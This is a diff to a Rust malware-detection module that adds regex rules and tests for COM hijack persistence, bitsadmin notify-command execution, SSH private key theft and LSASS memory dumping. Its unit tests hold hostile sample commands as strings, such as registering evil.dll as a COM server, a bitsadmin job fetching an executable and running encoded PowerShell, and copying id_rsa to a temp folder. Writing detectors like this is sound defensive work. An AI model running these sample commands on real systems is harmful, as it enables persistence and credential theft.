@@ -711,6 +711,10 @@ re_static!(RE_TASK_ACTION, r"(?:new-scheduledtaskaction|register-scheduledtask)\
 re_static!(RE_CERT_URL, r"-urlcache\b|-verifyctl\b");
 re_static!(RE_CERT_DECODE, r"-decode\b|-decodehex\b");
 re_static!(RE_BITS_TRANSFER, r"/transfer\b");
+re_static!(
+    RE_BITS_NOTIFY,
+    r"\bbitsadmin(?:\.exe)?\b[^\n]{0,260}/setnotifycmdline\b"
+);
 re_static!(RE_HTA_OR_PROTO, r"\.hta\b|vbscript:|javascript:");
 re_static!(RE_REGSVR_REMOTE, r"/i:https?://");
 re_static!(RE_MSI_REMOTE, r#"/i\s+["']?https?://"#);
@@ -1036,6 +1040,9 @@ re_static!(
     RE_CRED_WIFI_DUMP,
     r"\bnetsh(?:\.exe)?\s+wlan\s+show\s+profiles?\b[^\n]{0,200}\bkey\s*=\s*clear\b"
 );
+re_static!(RE_CRED_MINIDUMP_WRITE, r"\bminidumpwritedump\b");
+re_static!(RE_CRED_SSH_PATH, r"\.ssh\b");
+re_static!(RE_CRED_SSH_KEY, r"id_(?:rsa|ed25519|ecdsa|dsa)\b");
 re_static!(
     RE_STOP_CRITICAL,
     r#"\bstop-process\b[^\n]{0,100}(?:-name\s+)?["']?(winlogon|lsass|csrss|smss|wininit)\b"#
@@ -1060,6 +1067,16 @@ re_static!(
     r#"/v\s+["']?debugger\b|-name\s+["']?debugger\b|["']debugger["']\s*[,=]|\bdebugger\s*="#
 );
 re_static!(RE_EXPLORER_RUN, r"(?:policies[\\/]+)?explorer[\\/]+run\b");
+re_static!(RE_COM_CLSID, r"classes[\\/]+(?:wow6432node[\\/]+)?clsid[\\/]+");
+re_static!(RE_COM_SERVER_KEY, r"(?:inprocserver32|localserver32)\b");
+re_static!(
+    RE_COM_WRITE,
+    r"\breg(?:\.exe)?\s+add\b|reg\.?write\b|(?:set|new)-itemproperty\b|\bset-item\b|\.setvalue\s*\("
+);
+re_static!(
+    RE_COM_SUSPICIOUS_TARGET,
+    r#"%temp%|%tmp%|users[\\/]+public|/tmp/|[\\/]temp[\\/]|appdata[\\/]+local[\\/]+temp|downloads[\\/]+|scrobj\.dll|\.sct\b|jscript\.dll|vbscript\.dll|powershell(?:\.exe)?|wscript(?:\.exe)?|cscript(?:\.exe)?|mshta(?:\.exe)?|cmd(?:\.exe)?\b"#
+);
 re_static!(RE_DESKTOP_PATH, r"control panel\\+desktop\b");
 re_static!(RE_SCRNSAVE, r"\bscrnsave\.exe\b");
 re_static!(RE_REG_SETVALUE, r"\.setvalue\s*\(");
@@ -1285,6 +1302,38 @@ fn browser_credential_steal(low: &str) -> bool {
     false
 }
 
+fn lsass_minidump_api(low: &str) -> bool {
+    if !low.contains("lsass") || !RE_CRED_MINIDUMP_WRITE.is_match(low) {
+        return false;
+    }
+    for m in RE_CRED_MINIDUMP_WRITE.find_iter(low) {
+        let window = window_around(low, m.start(), m.end(), 600, 600);
+        if window.contains("lsass") {
+            return true;
+        }
+    }
+    false
+}
+
+fn ssh_private_key_steal(low: &str) -> bool {
+    if !RE_CRED_SSH_PATH.is_match(low) || !RE_CRED_SSH_KEY.is_match(low) {
+        return false;
+    }
+    for m in RE_CRED_SSH_KEY.find_iter(low) {
+        if low[m.end()..].starts_with(".pub") {
+            continue;
+        }
+        let window = window_around(low, m.start(), m.end(), 300, 300);
+        if RE_CRED_SSH_PATH.is_match(window)
+            && RE_CRED_BROWSER_ACTION.is_match(window)
+            && RE_CRED_BROWSER_DEST.is_match(window)
+        {
+            return true;
+        }
+    }
+    false
+}
+
 fn collect_credentials(ctx: &Ctx<'_>) -> Vec<Hit> {
     let low: &str = ctx.compact.as_ref();
     let has_cred_gate = low.contains("lsass")
@@ -1294,9 +1343,11 @@ fn collect_credentials(ctx: &Ctx<'_>) -> Vec<Hit> {
         || low.contains("sekurlsa")
         || low.contains("ntdsutil")
         || low.contains("esentutl")
+        || low.contains("minidumpwritedump")
         || (low.contains("reg") && low.contains("save"));
     if !has_cred_gate && !low.contains("login data") && !low.contains("logins.json")
         && !low.contains("key4.db") && !low.contains("cookies") && !low.contains("wlan")
+        && !RE_CRED_SSH_PATH.is_match(low)
     {
         return Vec::new();
     }
@@ -1307,12 +1358,16 @@ fn collect_credentials(ctx: &Ctx<'_>) -> Vec<Hit> {
             || RE_CRED_REG_SAVE.is_match(low)
             || RE_CRED_NTDSUTIL.is_match(low)
             || RE_CRED_MIMIKATZ.is_match(low)
-            || RE_CRED_ESENTUTL.is_match(low))
+            || RE_CRED_ESENTUTL.is_match(low)
+            || lsass_minidump_api(low))
     {
         hits.push(hit("credential_dump"));
     }
     if browser_credential_steal(low) {
         hits.push(hit("credential_browser_steal"));
+    }
+    if ssh_private_key_steal(low) {
+        hits.push(hit("credential_ssh_key_steal"));
     }
     if RE_CRED_WIFI_DUMP.is_match(low) {
         hits.push(hit("credential_wifi_dump"));
@@ -1482,6 +1537,9 @@ fn collect_downloaders(ctx: &Ctx<'_>) -> Vec<Hit> {
     if low.contains("bitsadmin") && RE_BITS_TRANSFER.is_match(low) && !url_text.is_empty() {
         hits.push(hit_detail("bitsadmin_download", take_chars(url_text, 60)));
     }
+    if RE_BITS_NOTIFY.is_match(low) {
+        hits.push(hit("bitsadmin_notify_exec"));
+    }
     if low.contains("mshta") && (!url_text.is_empty() || RE_HTA_OR_PROTO.is_match(low)) {
         hits.push(hit("mshta_remote"));
     }
@@ -1605,6 +1663,22 @@ fn explorer_run_persistence(low: &str) -> bool {
     for m in RE_EXPLORER_RUN.find_iter(low) {
         let window = window_around(low, m.start(), m.end(), 220, 220);
         if RE_REG_WRITE.is_match(window) || RE_REG_SETVALUE.is_match(window) {
+            return true;
+        }
+    }
+    false
+}
+
+fn com_hijack(low: &str) -> bool {
+    if !RE_COM_CLSID.is_match(low) || !RE_COM_SERVER_KEY.is_match(low) {
+        return false;
+    }
+    for m in RE_COM_CLSID.find_iter(low) {
+        let window = window_around(low, m.start(), m.end(), 300, 420);
+        if RE_COM_SERVER_KEY.is_match(window)
+            && RE_COM_WRITE.is_match(window)
+            && RE_COM_SUSPICIOUS_TARGET.is_match(window)
+        {
             return true;
         }
     }
@@ -1776,6 +1850,9 @@ fn collect_persistence(ctx: &Ctx<'_>) -> Vec<Hit> {
     }
     if explorer_run_persistence(low) {
         hits.push(hit("persist_explorer_run"));
+    }
+    if com_hijack(low) {
+        hits.push(hit("persist_com_hijack"));
     }
     if screensaver_persistence(low) {
         hits.push(hit("persist_screensaver"));
@@ -3024,6 +3101,37 @@ mod tests {
         assert!(!ids(ps_log_query, "bat").contains(&"defense_powershell_logging_disable".to_string()));
         let ps_log_on = "reg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\PowerShell\\ScriptBlockLogging\" /v EnableScriptBlockLogging /t REG_DWORD /d 1 /f\r\n";
         assert!(!ids(ps_log_on, "bat").contains(&"defense_powershell_logging_disable".to_string()));
+    }
+
+    #[test]
+    fn com_hijack_bits_notify_ssh_key_and_lsass_api_rules() {
+        let com = "reg add \"HKCU\\Software\\Classes\\CLSID\\{11111111-2222-3333-4444-555555555555}\\InprocServer32\" /ve /d \"C:\\Users\\Public\\evil.dll\" /t REG_SZ /f\r\n";
+        assert!(ids(com, "bat").contains(&"persist_com_hijack".to_string()));
+        let com_ps = "$k = [Microsoft.Win32.Registry]::CurrentUser.CreateSubKey('Software\\Classes\\CLSID\\{11111111-2222-3333-4444-555555555555}\\InprocServer32'); $k.SetValue('', 'C:\\Temp\\evil.dll')\n";
+        assert!(ids(com_ps, "ps1").contains(&"persist_com_hijack".to_string()));
+        let com_query = "reg query \"HKCU\\Software\\Classes\\CLSID\\{11111111-2222-3333-4444-555555555555}\\InprocServer32\" /ve\r\n";
+        assert!(!ids(com_query, "bat").contains(&"persist_com_hijack".to_string()));
+        let com_legit = "reg add \"HKCU\\Software\\Classes\\CLSID\\{11111111-2222-3333-4444-555555555555}\\InprocServer32\" /ve /d \"C:\\Program Files\\Vendor\\app.dll\" /t REG_SZ /f\r\n";
+        assert!(!ids(com_legit, "bat").contains(&"persist_com_hijack".to_string()));
+
+        let bits = "bitsadmin /create job /addfile job http://x/a.exe C:\\temp\\a.exe /SetNotifyCmdLine job powershell.exe -enc AAA /resume job\r\n";
+        assert!(ids(bits, "bat").contains(&"bitsadmin_notify_exec".to_string()));
+        let bits_plain = "bitsadmin /transfer job http://x/a.exe C:\\temp\\a.exe\r\n";
+        assert!(!ids(bits_plain, "bat").contains(&"bitsadmin_notify_exec".to_string()));
+
+        let ssh = "copy \"%USERPROFILE%\\.ssh\\id_rsa\" \"%TEMP%\\k.dat\"\r\n";
+        assert!(ids(ssh, "bat").contains(&"credential_ssh_key_steal".to_string()));
+        let ssh_zip = "Compress-Archive -Path \"$env:USERPROFILE\\.ssh\\id_ed25519\" -DestinationPath \"$env:TEMP\\k.zip\"\n";
+        assert!(ids(ssh_zip, "ps1").contains(&"credential_ssh_key_steal".to_string()));
+        let ssh_pub = "copy \"%USERPROFILE%\\.ssh\\id_rsa.pub\" \"%TEMP%\\k.pub\"\r\n";
+        assert!(!ids(ssh_pub, "bat").contains(&"credential_ssh_key_steal".to_string()));
+        let ssh_gen = "ssh-keygen -t ed25519 -f \"$env:USERPROFILE\\.ssh\\id_ed25519\"\n";
+        assert!(!ids(ssh_gen, "ps1").contains(&"credential_ssh_key_steal".to_string()));
+
+        let dump = "MiniDumpWriteDump(h, pid, f, 0, 0, 0, 0); // target lsass.exe\n";
+        assert!(ids(dump, "ps1").contains(&"credential_dump".to_string()));
+        let dump_other = "MiniDumpWriteDump(h, pid, f, 0, 0, 0, 0); // target notepad.exe\n";
+        assert!(!ids(dump_other, "ps1").contains(&"credential_dump".to_string()));
     }
 
     #[test]
